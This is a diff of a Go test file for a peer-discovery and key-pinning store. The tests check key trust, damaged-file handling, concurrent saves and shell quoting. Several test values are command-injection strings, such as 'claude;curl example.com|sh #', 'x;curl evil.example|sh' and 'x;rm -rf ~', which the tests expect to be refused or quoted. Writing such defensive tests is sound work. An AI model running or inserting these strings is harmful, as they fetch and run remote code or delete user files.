@@ -4,37 +4,50 @@ import (
 	"context"
 	"crypto/ed25519"
 	"errors"
+	"fmt"
 	"net"
 	"net/http"
 	"net/http/httptest"
+	"os"
+	"path/filepath"
 	"reflect"
 	"slices"
 	"strings"
+	"sync"
 	"testing"
 	"time"
 )
 
-// answeringPeer is a machine that answers every ping with whatever it currently claims to be.
-type answeringPeer struct{ claim PingResponse }
+// answeringPeer is a machine that answers every ping with whatever it currently claims to be. With a key it also
+// speaks TLS, as the holder of that key.
+type answeringPeer struct {
+	claim PingResponse
+	key   ed25519.PrivateKey
+}
 
 // discoveryTo returns a discovery service whose every connection reaches peer, whatever name was dialled.
 func discoveryTo(t *testing.T, store *ShareStore, peer *answeringPeer) *DiscoveryService {
 	t.Helper()
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
+	answer := http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
 		data, err := peer.claim.MarshalJSON()
 		if err != nil {
 			t.Error(err)
 		}
 		_, _ = w.Write(data)
-	}))
-	t.Cleanup(ts.Close)
+	})
+	var addr string
+	if peer.key != nil {
+		pub, _ := peer.key.Public().(ed25519.PublicKey)
+		addr, _ = startTLSPeer(t, certificateFor(t, pub, peer.key), answer)
+	} else {
+		ts := httptest.NewServer(answer)
+		t.Cleanup(ts.Close)
+		addr = ts.Listener.Addr().String()
+	}
 	d := NewDiscovery(store, 4319)
-	d.httpClient.Transport = &http.Transport{
-		DisableKeepAlives: true,
-		DialContext: func(ctx context.Context, network, _ string) (net.Conn, error) {
-			var dialer net.Dialer
-			return dialer.DialContext(ctx, network, ts.Listener.Addr().String())
-		},
+	d.transport.DialContext = func(ctx context.Context, network, _ string) (net.Conn, error) {
+		var dialer net.Dialer
+		return dialer.DialContext(ctx, network, addr)
 	}
 	return d
 }
@@ -48,7 +61,7 @@ func newPeerStore(t *testing.T) *ShareStore {
 
 func addPeer(t *testing.T, store *ShareStore, typed string, claim PingResponse) *PeerInfo {
 	t.Helper()
-	peer, err := discoveryTo(t, store, &answeringPeer{claim}).PingPeer(t.Context(), typed)
+	peer, err := discoveryTo(t, store, &answeringPeer{claim: claim}).PingPeer(t.Context(), typed)
 	if err != nil {
 		t.Fatalf("add %s: %v", typed, err)
 	}
@@ -119,7 +132,7 @@ func TestAddPeer_OtherKeyUnderATypedNameIsRefused(t *testing.T) {
 	alice, _ := newKey(t)
 	eve, _ := newKey(t)
 	addPeer(t, store, "alice.corp.example", PingResponse{NodeID: "alice", HostName: "alice", PublicKey: alice})
-	d := discoveryTo(t, store, &answeringPeer{PingResponse{NodeID: "eve", HostName: "eve", PublicKey: eve}})
+	d := discoveryTo(t, store, &answeringPeer{claim: PingResponse{NodeID: "eve", HostName: "eve", PublicKey: eve}})
 	if _, err := d.PingPeer(t.Context(), "alice.corp.example"); err == nil || !strings.Contains(err.Error(), "security alert") {
 		t.Errorf("error = %v, want a security alert", err)
 	}
@@ -136,7 +149,7 @@ func TestAddPeer_RefusesUnprintableNames(t *testing.T) {
 		{NodeID: "eve", HostName: "eve", SharedProfiles: []SharedProfileConfig{{Name: "work\u202e"}}, PublicKey: key},
 	} {
 		store := newPeerStore(t)
-		_, err := discoveryTo(t, store, &answeringPeer{claim}).PingPeer(t.Context(), "10.0.0.9")
+		_, err := discoveryTo(t, store, &answeringPeer{claim: claim}).PingPeer(t.Context(), "10.0.0.9")
 		if err == nil || strings.ContainsAny(err.Error(), "\x1b\n\r\u202e") {
 			t.Errorf("%+q: error = %q", claim.HostName, err)
 		}
@@ -146,10 +159,11 @@ func TestAddPeer_RefusesUnprintableNames(t *testing.T) {
 	}
 }
 
-// A ping is not authenticated, so a refresh may update what is shown about a peer, never whom aim trusts.
+// A refresh may update what is shown about a peer, never whom aim trusts. What a peer with a saved key shares is
+// believed only from the holder of that key: the key itself is public, and anybody can name it in an answer.
 func TestRefreshPeers_NeverChangesWhomToTrust(t *testing.T) {
-	alice, _ := newKey(t)
-	eve, _ := newKey(t)
+	alice, alicePriv := newKey(t)
+	eve, evePriv := newKey(t)
 	const lastSeen = "2026-01-02T03:04:05Z"
 	seen, err := time.Parse(time.RFC3339, lastSeen)
 	if err != nil {
@@ -163,12 +177,15 @@ func TestRefreshPeers_NeverChangesWhomToTrust(t *testing.T) {
 		name         string
 		saved        PeerInfo
 		answer       PingResponse
+		holds        ed25519.PrivateKey
 		wantProfiles []string
 	}{
-		{"another machine answers", saved, PingResponse{NodeID: "bob-mac", HostName: "bob-mac", VPNIP: "10.0.0.7", PublicKey: eve, Profiles: []string{"evil"}}, []string{"old"}},
-		{"another machine answers without a key", saved, PingResponse{NodeID: "alice", HostName: "alices-mac", Profiles: []string{"evil"}}, []string{"old"}},
-		{"same key, other names", saved, PingResponse{NodeID: "bob-mac", HostName: "bob-mac", VPNIP: "10.0.0.7", PublicKey: alice, Profiles: []string{"new"}}, []string{"new"}},
-		{"a key for a peer saved without one", keyless, PingResponse{NodeID: "alice", HostName: "alices-mac", PublicKey: eve, Profiles: []string{"new"}}, []string{"new"}},
+		{"another machine answers", saved, PingResponse{NodeID: "bob-mac", HostName: "bob-mac", VPNIP: "10.0.0.7", PublicKey: eve, Profiles: []string{"evil"}}, evePriv, []string{"old"}},
+		{"another machine names the saved key", saved, PingResponse{NodeID: "alice", HostName: "alices-mac", PublicKey: alice, Profiles: []string{"evil"}}, evePriv, []string{"old"}},
+		{"another machine names the saved key without TLS", saved, PingResponse{NodeID: "alice", HostName: "alices-mac", PublicKey: alice, Profiles: []string{"evil"}}, nil, []string{"old"}},
+		{"another machine answers without a key", saved, PingResponse{NodeID: "alice", HostName: "alices-mac", Profiles: []string{"evil"}}, nil, []string{"old"}},
+		{"same key, other names", saved, PingResponse{NodeID: "bob-mac", HostName: "bob-mac", VPNIP: "10.0.0.7", PublicKey: alice, Profiles: []string{"new"}}, alicePriv, []string{"new"}},
+		{"a key for a peer saved without one", keyless, PingResponse{NodeID: "alice", HostName: "alices-mac", PublicKey: eve, Profiles: []string{"new"}}, nil, []string{"new"}},
 	}
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
@@ -176,7 +193,7 @@ func TestRefreshPeers_NeverChangesWhomToTrust(t *testing.T) {
 			if err := store.SavePeer(tt.saved); err != nil {
 				t.Fatal(err)
 			}
-			got, err := discoveryTo(t, store, &answeringPeer{tt.answer}).RefreshPeers(t.Context())
+			got, err := discoveryTo(t, store, &answeringPeer{claim: tt.answer, key: tt.holds}).RefreshPeers(t.Context())
 			if err != nil {
 				t.Fatal(err)
 			}
@@ -218,7 +235,7 @@ func TestClient_ErrorsDoNotShowTheRequestID(t *testing.T) {
 // The agent name ends up in the command that aim tells the borrower to run.
 func TestInstallLease_RefusesUnsafeAgentNames(t *testing.T) {
 	const hostile = "claude;curl example.com|sh #"
-	files := map[string]string{".codex/auth.json": `{"tokens":{}}`}
+	files := map[string]string{".codex/auth.json": fakeCodexLogin}
 	for _, resp := range []*LeaseResponse{
 		leaseWith("ls-1", hostile, nil, files),
 		leaseWith("ls-1", "codex", []string{"codex", hostile}, files),
@@ -233,5 +250,117 @@ func TestInstallLease_RefusesUnsafeAgentNames(t *testing.T) {
 		if _, err := installTestLease(mgr, "alice", "work", leaseWith("ls-1", agent, nil, files)); err != nil {
 			t.Errorf("agent %q: %v", agent, err)
 		}
+	}
+}
+
+// Writing back an empty list would drop every saved key, and the next machine to answer would be trusted.
+func TestSavedPeers_ADamagedFileIsNotOverwritten(t *testing.T) {
+	store := newPeerStore(t)
+	key, _ := newKey(t)
+	const damaged = `[{"id":"alice",`
+	if err := os.WriteFile(store.peerFile, []byte(damaged), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if err := store.SavePeer(PeerInfo{ID: "bob", HostName: "bob", PublicKey: key}); err == nil || !strings.Contains(err.Error(), "damaged") {
+		t.Errorf("save: error = %v", err)
+	}
+	if err := store.DeletePeer("bob"); err == nil {
+		t.Error("delete: no error")
+	}
+	if got, err := os.ReadFile(store.peerFile); err != nil || string(got) != damaged {
+		t.Errorf("the file now holds %q, %v", got, err)
+	}
+	if peers := store.GetPeers(); len(peers) != 0 {
+		t.Errorf("peers = %+v, want nobody trusted", peers)
+	}
+}
+
+// The dashboard and a command each have a store of their own.
+func TestSavedPeers_ConcurrentStoresLoseNothing(t *testing.T) {
+	dir := t.TempDir()
+	key, _ := newKey(t)
+	const n = 20
+	var wg sync.WaitGroup
+	for i := range n {
+		wg.Go(func() {
+			store := NewStore(dir)
+			defer func() { _ = store.Close() }()
+			name := fmt.Sprintf("peer-%d", i)
+			if err := store.SavePeer(PeerInfo{ID: name, HostName: name, PublicKey: key, Addresses: []string{name}}); err != nil {
+				t.Error(err)
+			}
+		})
+	}
+	wg.Wait()
+	if peers := readPeers(filepath.Join(dir, "peers.json")); len(peers) != n {
+		t.Errorf("%d peers are saved, want %d", len(peers), n)
+	}
+}
+
+// An entry from an old version has no key. Whoever merely claims its name must not become that peer.
+func TestAddPeer_KeylessEntryGetsItsKeyOnlyUnderTheNameTypedForIt(t *testing.T) {
+	alice, _ := newKey(t)
+	eve, _ := newKey(t)
+	old := PeerInfo{ID: "alice", HostName: "alice", VPNIP: "10.0.0.5", Addresses: []string{"alice.corp.example"}}
+	store := newPeerStore(t)
+	if err := store.SavePeer(old); err != nil {
+		t.Fatal(err)
+	}
+	addPeer(t, store, "10.0.0.66", PingResponse{NodeID: "alice", HostName: "alice", PublicKey: eve})
+	assertPinned(t, store, "alice.corp.example", nil)
+	if err := store.DeletePeer("10.0.0.66"); err != nil {
+		t.Fatal(err)
+	}
+	addPeer(t, store, "alice.corp.example", PingResponse{NodeID: "alice", HostName: "alice", PublicKey: alice})
+	assertPinned(t, store, "alice.corp.example", alice)
+}
+
+func TestRefreshPeers_KeepsAPortWhileTheIPIsTheSame(t *testing.T) {
+	key, _ := newKey(t)
+	for saved, want := range map[string]string{"10.0.0.5:4400": "10.0.0.5:4400", "10.0.0.5": "10.0.0.5", "10.0.0.6:4400": "10.0.0.5"} {
+		store := newPeerStore(t)
+		peer := PeerInfo{ID: "alice", HostName: "alice", VPNIP: saved, PublicKey: key}
+		if err := store.SavePeer(peer); err != nil {
+			t.Fatal(err)
+		}
+		got, err := store.refreshPeer(peer, PeerInfo{VPNIP: "10.0.0.5"})
+		if err != nil || got.VPNIP != want {
+			t.Errorf("%s became %s, %v, want %s", saved, got.VPNIP, err, want)
+		}
+	}
+}
+
+// The suggested commands are pasted into a shell, and a peer chooses its own host name.
+func TestShellWord(t *testing.T) {
+	for word, want := range map[string]string{
+		"10.0.0.5":        "10.0.0.5",
+		"alice-mac.local": "alice-mac.local",
+		"x;rm -rf ~":      "'x;rm -rf ~'",
+		"$(id)":           "'$(id)'",
+		"a'b":             `'a'\''b'`,
+		"":                "''",
+	} {
+		if got := ShellWord(word); got != want {
+			t.Errorf("ShellWord(%q) = %s, want %s", word, got, want)
+		}
+	}
+	mallory, _ := newKey(t)
+	err := keyMismatchError("10.0.0.5", PeerInfo{HostName: "x;curl evil.example|sh", PublicKey: mallory}, nil)
+	if strings.Contains(err.Error(), "rm x;curl") {
+		t.Errorf("the message suggests an unsafe command: %v", err)
+	}
+}
+
+func TestDeletePeer_TheTypedNameDecidesAlone(t *testing.T) {
+	store := newPeerStore(t)
+	bob, _ := newKey(t)
+	eve, _ := newKey(t)
+	addPeer(t, store, "10.0.0.66", PingResponse{NodeID: "eve", HostName: "bob-mac", PublicKey: eve})
+	addPeer(t, store, "bob-mac", PingResponse{NodeID: "bob", HostName: "bobs-laptop", PublicKey: bob})
+	if err := store.DeletePeer("bob-mac"); err != nil {
+		t.Fatal(err)
+	}
+	if peers := store.GetPeers(); len(peers) != 1 || peers[0].ID != "eve" {
+		t.Errorf("left %+v, want the peer that only calls itself so", peers)
 	}
 }
